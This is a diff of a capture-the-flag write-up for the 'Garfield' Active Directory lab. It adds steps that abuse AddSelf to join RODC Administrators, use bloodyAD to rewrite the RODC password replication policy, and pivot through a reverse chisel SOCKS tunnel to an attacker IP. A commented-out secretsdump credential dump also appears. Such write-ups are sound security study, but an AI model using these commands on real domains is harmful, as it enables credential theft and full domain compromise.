@@ -4,15 +4,16 @@
 
 | | |
 | :--- | :--- |
-| **Target / Hostname** | `DC01.garfield.htb` (`10.129.244.207`) |
-| **Operating System** | Windows Server (Active Directory) |
+| **Targets** | `DC01.garfield.htb` (`10.129.114.124`) `RODC01.garfield.htb` (`192.168.100.2`)|
+| **Target Environment** | Microsoft Windows Server - Active Directory Domain Services (AD DS) |
+| **Assessment Type** |  Internal Active Directory Infrastructure Penetration Test |
 | **Difficulty** | `Hard` |
 | **Operator / Author** | **ANXS3C** |
 
 
 > **Disclaimer & Terms of Use**
 > 
-> This writeup is published strictly for **educational purposes, authorized security research, and defensive awareness**. All techniques, commands, and exploitation steps documented herein were performed exclusively within a controlled, authorized virtual lab environment (**Hack The Box**).
+> This writeup is published strictly for **educational purposes, authorized security research, and defensive awareness**. All techniques, commands, and exploitation steps documented herein were performed exclusively within a controlled, authorized virtual lab environment.
 > 
 > **Do not** attempt to apply these methods against any system, network, or infrastructure without explicit, prior written authorization from the system owner. Unauthorized access to computer systems is illegal. The author (**ANXS3C**) assumes no responsibility or liability for any misuse, damage, or legal consequences resulting from the information provided in this repository.
 
@@ -23,10 +24,15 @@
 As is common in real life pentests, you will start the Garfield box with credentials for the following account `j.arbuckle` / `Th1sD4mnC4t!@1978`
 
 ## About
-Garfield is a hard-difficulty Windows Active Directory machine that focuses on `ACL abuse` and `RODC misconfigurations`. Starting from a low-privileged domain user, we identify **writable attributes** through manual **ACL enumeration** and exploit the `scriptPath property` to gain **code execution**. 
+Garfield is a hard-difficulty Windows Active Directory machine that focuses on `ACL abuse` and `RODC misconfigurations`. Starting from a low-privileged domain user, we identify **writable attributes** through manual **ACL enumeration** and exploit the `scriptPath property` to gain **code execution**, **The attack chain** progresses through **password reset abuse**, followed by **RODC attribute manipulation**, ultimately leading to extraction of privileged credentials and **full domain compromise**
 
-**The attack chain** progresses through **password reset abuse**, followed by **RODC attribute manipulation**, ultimately leading to extraction of privileged credentials and **full domain compromise**
+## Engagement Overview
 
+This assessment examined the security posture of the `GARFIELD.HTB` Active Directory environment, focusing on weaknesses in identity and access management, domain object permissions, and Read-Only Domain Controller (RODC) configuration.
+
+The assessment followed an enumeration-driven approach to identify exploitable attack paths, assess privilege boundaries, and evaluate the security implications of misconfigurations across the domain infrastructure
+
+<br>
 
 ## Reconnaissance
 **Discover open ports**
@@ -40,17 +46,17 @@ nmap -Pn -vv --min-rate 5000 -p- --open $target -oN open-ports
 ```bash
 .
 ..
-Discovered open port 135/tcp on 10.129.244.207
-Discovered open port 3389/tcp on 10.129.244.207
-Discovered open port 139/tcp on 10.129.244.207
-Discovered open port 53/tcp on 10.129.244.207
-Discovered open port 464/tcp on 10.129.244.207
-Discovered open port 445/tcp on 10.129.244.207
-Discovered open port 3268/tcp on 10.129.244.207
-Discovered open port 389/tcp on 10.129.244.207
-Discovered open port 593/tcp on 10.129.244.207
-Discovered open port 636/tcp on 10.129.244.207
-Discovered open port 88/tcp on 10.129.244.207
+Discovered open port 135/tcp on 10.129.114.124
+Discovered open port 3389/tcp on 10.129.114.124
+Discovered open port 139/tcp on 10.129.114.124
+Discovered open port 53/tcp on 10.129.114.124
+Discovered open port 464/tcp on 10.129.114.124
+Discovered open port 445/tcp on 10.129.114.124
+Discovered open port 3268/tcp on 10.129.114.124
+Discovered open port 389/tcp on 10.129.114.124
+Discovered open port 593/tcp on 10.129.114.124
+Discovered open port 636/tcp on 10.129.114.124
+Discovered open port 88/tcp on 10.129.114.124
 ..
 .
 ```
@@ -337,7 +343,7 @@ My objective was to analyze the domain's attack paths, identify privilege relati
 
 
 ```bash
-bloodhound-python -ns 10.129.244.207 -d garfield.htb -dc DC01.garfield.htb -u 'j.arbuckle' -p 'Th1sD4mnC4t!@1978' -c All
+bloodhound-python -ns 10.129.114.124 -d garfield.htb -dc DC01.garfield.htb -u 'j.arbuckle' -p 'Th1sD4mnC4t!@1978' -c All
 ```
 <img src='./imgs/bloodhound-enum1.png'>
 
@@ -472,7 +478,6 @@ As result I received a reverse shell connection as `GARFIELD\l.wilson`, successf
 
 <br><br>
 
-
 ---
 
 ## Privilege Escalation (`l.wilson` to `l.wilson_adm`)
@@ -509,11 +514,214 @@ evil-winrm -i $target -u 'l.wilson_adm' -p 'RedTeam@2026'
 
 > **Current Attack Chain Status:** `j.arbuckle` -> `l.wilson` -> `l.wilson_adm`
 
-
-
+<br><br>
 
 ---
 
+## Privilege Escalation (RODC)
+
+### l.wilson_adm & RODC Enumeration
+
+<img src='./imgs/bloodhound-enum-l-wilson-adm-addself-rodcadm-grp-1.png'>
+<img src='./imgs/bloodhound-enum-l-wilson-adm-addself-rodcadm-grp.png'>
+
+The analysis revealed that **l.wilson_adm** had the `AddSelf` permission over the `RODC Administrators` group 
+
+This permission allowed the account to add itself as a member of the group, potentially providing administrative privileges over the RODC
+
+<br>
+
+### Abusing RODC Administrators Group Membership (AddSelf)
+
+I leveraged this permission to **add** `l.wilson_adm` to the `RODC Administrator` group:
+
+ ```bash
+bloodyAD -d garfield.htb --host dc01.garfield.htb -u 'l.wilson_adm' -p 'RedTeam@2026' add groupMember "RODC Administrators" 'l.wilson_adm'
+```
+
+<img src='./imgs/addself_l_wilson_adm1.png'>
+
+The operation succeeded, and l.wilson_adm was added to the RODC Administrators group
+
+This provided the group membership required for the next stage of the RODC attack chain
+
+<br>
+
+### Enumerating the Password Replication Policy (PRP)
+
+With membership in the RODC Administrators group, I proceeded to examine the RODC's Password Replication Policy (PRP)
+
+The `msDS-RevealOnDemandGroup` attribute specifies which security principals are permitted to have their credentials replicated and cached on the RODC
+
+<br>I first inspected this attribute on the RODC01$ computer account:
+
+```bash
+bloodyAD -d garfield.htb --host dc01.garfield.htb -u 'l.wilson_adm' -p 'RedTeam@2026' get object 'RODC01$' --attr msDS-RevealOnDemandGroup
+```
+
+<img src='./imgs/get-check-revalondemandgroup.png'>
+
+The output showed that the allowed list contained only the Allowed RODC Password Replication Group
+
+<br>I also examined the `msDS-NeverRevealGroup` attribute to identify accounts explicitly excluded from password replication
+
+```bash
+bloodyAD -d garfield.htb --host dc01.garfield.htb -u 'l.wilson_adm' -p 'RedTeam@2026' get object 'RODC01$' --attr msDS-NeverRevealGroup
+```
+
+<img src='./imgs/get-check-neverrevalgroup.png'>
+
+<br>
+
+### Modifying RODC Configuration and Password Replication Policy (PRP)
+
+<br>After identifying the existing **PRP configuration**, I modified the msDS-RevealOnDemandGroup attribute to include the `Domain Admins` group alongside the existing allowed group:
+
+```bash
+bloodyAD -d garfield.htb --host dc01.garfield.htb -u 'l.wilson_adm' -p 'RedTeam@2026' set object 'RODC01$' msDS-RevealOnDemandGroup -v 'CN=Allowed RODC Password Replication Group,CN=Users,DC=garfield,DC=htb' -v 'CN=Domain Admins,CN=Users,DC=garfield,DC=htb'
+```
+<img src='./imgs/update-revalondemandgroup-add-domainusersgrp.png'>
+
+<br>To verify the modification, I queried the attribute again:
+
+```bash
+bloodyAD -d garfield.htb --host dc01.garfield.htb -u 'l.wilson_adm' -p 'RedTeam@2026' get object 'RODC01$' --attr msDS-RevealOnDemandGroup
+```
+
+<img src='./imgs/get-check-neverrevalgroup2.png'>
+
+The update was successful, allowing `Domain Admin accounts` to be eligible for **password replication** to the **RODC**
+
+<br>I then modified the `managedBy` attribute of the `RODC01$` computer object, setting it to `l.wilson_adm`
+
+```bash
+bloodyAD -d garfield.htb --host dc01.garfield.htb -u 'l.wilson_adm' -p 'RedTeam@2026' set object 'RODC01$' managedBy -v "CN=Liz Wilson ADM,CN=Users,DC=garfield,DC=htb"
+```
+
+<img src='./imgs/modify-managedby-attr-setto_lwilsonadm.png'><br>
+
+<br>To verify the modification, I queried the attribute again:
+
+```bash
+bloodyAD -d garfield.htb --host dc01.garfield.htb -u 'l.wilson_adm' -p 'RedTeam@2026' get object 'RODC01$' --attr managedBy
+```
+
+<img src='./imgs/get-check-managedby-attrb.png'>
+
+The output confirmed that **RODC01$** was now managed by **l.wilson_adm**
+
+<br>
+
+### Identifying the Internal RODC
+
+To understand the network layout, I first inspected the network configuration of `DC01` from my winrm session:
+
+```powershell
+*Evil-WinRM* PS C:\Users\l.wilson_adm> ipconfig
+```
+
+<img src='./imgs/netconf-enum.png'>
+
+The output revealed that `DC01` had two network interfaces:
+
+- `vEthernet (Switch01)`: `192.168.100.1/24`, connected to an internal network
+- `Ethernet0 3`: `10.129.114.124/16`, connected to the htb network
+
+<br>
+
+I then queried DNS to identify the IP address of the RODC:
+
+```powershell
+*Evil-WinRM* PS C:\Users\l.wilson_adm> nslookup RODC01.garfield.htb
+```
+
+<img src='./imgs/netconf-enum-internalnet.png'>
+
+The hostname resolved to `192.168.100.2`, placing `RODC01` on the same internal subnet as `DC01` (`192.168.100.0/24`).
+
+<br>I then verified connectivity between the two hosts:
+
+```powershell
+*Evil-WinRM* PS C:\Users\l.wilson_adm> ping 192.168.100.2
+```
+
+<img src='./imgs/net-conf-enum-ping-btw-dcs.png'>
+
+The successful response confirmed that `DC01` could communicate with `RODC01`
+
+However, my attacking machine had no direct route to this internal subnet, making network pivoting through `DC01` necessary
+
+<br>
+
+## Pivoting - Establishing a SOCKS Tunnel to the internal network
+
+I used chisel to establish a reverse socks tunnel, allowing me to route traffic from my attacking machine through the compromised domain controller and access hosts on the internal network
+
+Before establishing the SOCKS tunnel, I transferred the chisel binary to `DC01` through the existing winrm session running as `l.wilson_adm`:
+
+```powershell
+*Evil-WinRM* PS C:\Users\l.wilson_adm> upload chisel.exe
+```
+
+on my attacking machine, I started the chisel server on port 7272 with reverse tunneling enabled:
+
+```bash
+./chisel server -p 7272 --reverse
+```
+
+<img src='./imgs/startchisel1.png'>
+
+<br>Then, from the winrm session on **DC01** as **l.wilson_adm**, I connected the **chisel client** back to my **attacking machine** and requested a **reverse SOCKS proxy**:
+
+```bash
+.\chisel.exe client 10.10.14.158:7272 R:socks
+```
+
+<img src='./imgs/chisel-connected.png'>
+
+The client successfully connected to the server, and the server confirmed that the reverse SOCKS proxy was listening on 127.0.0.1:1080. This established a pivot through DC01, allowing me to route traffic from my attacking machine to the internal network (RODC)
+
 <br><br>
 
-(I will share the next part of this writeup next week)
+<!-- 
+To verify that the SOCKS tunnel provided access to the internal network, I tested connectivity to the SMB service on `RODC01` through proxychains:
+
+```bash
+proxychains -q nc -zv -w 5 192.168.100.2 445
+proxychains -q nmap -vv -Pn -sT -p- --open 192.168.100.2
+proxychains -q nmap -vv -Pn -sT --top-ports 500 --open 192.168.100.2
+```
+
+<img src='[def]'>
+
+The connection succeeded, confirming that I could reach `RODC01` over TCP port `445` through the established Chisel tunnel
+
+### Dumping Credentials from the RODC
+With connectivity to the RODC confirmed, I used Impacket's secretsdump.py to extract the locally stored account credentials and Kerberos keys
+
+```bash
+proxychains -q impacket-secretsdump 'garfield.htb/l.wilson_adm:<PASSWORD>@192.168.100.2' -use-vss
+```
+
+The command successfully connected to RODC01 through the SOCKS proxy and retrieved the available password hashes and Kerberos keys
+
+### Enumerating RODC-Specific Kerberos Configuration
+### Forging an RODC-Specific Golden Ticket
+### Exploiting the Kerberos Key List Request
+### Administrator Access
+
+-->
+
+I will publish the remaining phases of this write-up next week
+
+<br>
+
+> Dumping Credentials from the RODC
+
+> Enumerating RODC-Specific Kerberos Configuration
+
+> Forging an RODC-Specific Golden Ticket
+
+> Exploiting the Kerberos Key List Request
+
+> Administrator Access
